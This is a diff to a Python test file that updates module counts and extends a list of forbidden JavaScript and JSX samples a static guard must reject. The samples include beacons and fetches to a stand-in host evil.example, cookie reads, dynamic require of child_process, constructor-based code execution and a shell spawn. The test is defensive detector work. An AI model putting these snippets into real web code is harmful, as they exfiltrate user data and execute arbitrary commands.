@@ -423,11 +423,11 @@ def test_purity_studio_and_ports_zero_forbidden_imports_and_no_graph() -> None:
     graph_files = [path for path in non_test_studio if path.name == "graph.py"]
     pure_studio = [path for path in non_test_studio if path.name != "graph.py"]
     pure_files = [*pure_studio, _STUDIO_PORT_PATH]
-    # Enforce 1 quarantined ADK module (`graph.py`) and 17 pure modules (16 studio + studio_port).
+    # Enforce 1 quarantined ADK module (`graph.py`) and 18 pure modules (17 studio + studio_port).
     assert len(graph_files) == 1
-    assert len(pure_files) == 17
+    assert len(pure_files) == 18
 
-    # Walk every AST node across all 17 pure files and 1 quarantined `graph.py`.
+    # Walk every AST node across all 18 pure files and 1 quarantined `graph.py`.
     violations: list[str] = []
     graph_imports_adk = False
     for py_file in [*pure_files, *graph_files]:
@@ -594,6 +594,31 @@ def test_p2_ec02_js_scene_static_guard_and_style_dispatch() -> None:
         '<script src="https://evil.example/evil.js"></script>',
         '@import url("https://evil.example/leak.css");',
         "import x from 'https://evil.example/lib.mjs';",
+        "import os from 'node:os';",
+        "import 'bun:sqlite';",
+        "import std from 'deno:std';",
+        "import path from 'path';",
+        "const vm = require('vm');",
+        "export const X = () => <div dangerouslySetInnerHTML={{ __html: 'a' }} />;",
+        "window.open('https://evil.example');",
+        "const c = document.cookie;",
+        "<img src='https://evil.example/a.png' />",
+        "<iframe src='https://evil.example'></iframe>",
+        "const s = { background: \"url('https://evil.example/bg.png')\" };",
+        "Bun.spawn(['sh']);",
+        "const f = globalThis['fetch']('https://evil.example');",
+        # Zero-Trust audit bypass regressions: dynamic require, prototype RCE, beacons, JSX URLs.
+        "const r = require('child_' + 'process');",
+        "const fn = [].constructor.constructor('return 1')();",
+        "const g = globalThis.process;",
+        "navigator.sendBeacon('https://evil.example', 'x');",
+        "const es = new EventSource('https://evil.example');",
+        "const w = new Worker('w.js');",
+        "document.write('<p>x</p>');",
+        "self['fetch']('https://evil.example');",
+        '<img src={"https://evil.example/a.png"} />',
+        "<Img src={`https://evil.example/a.png`} />",
+        '<Video src="https://evil.example/v.mp4" />',
     ]
     for sample in forbidden_js_samples:
         with pytest.raises(StaticGuardError):
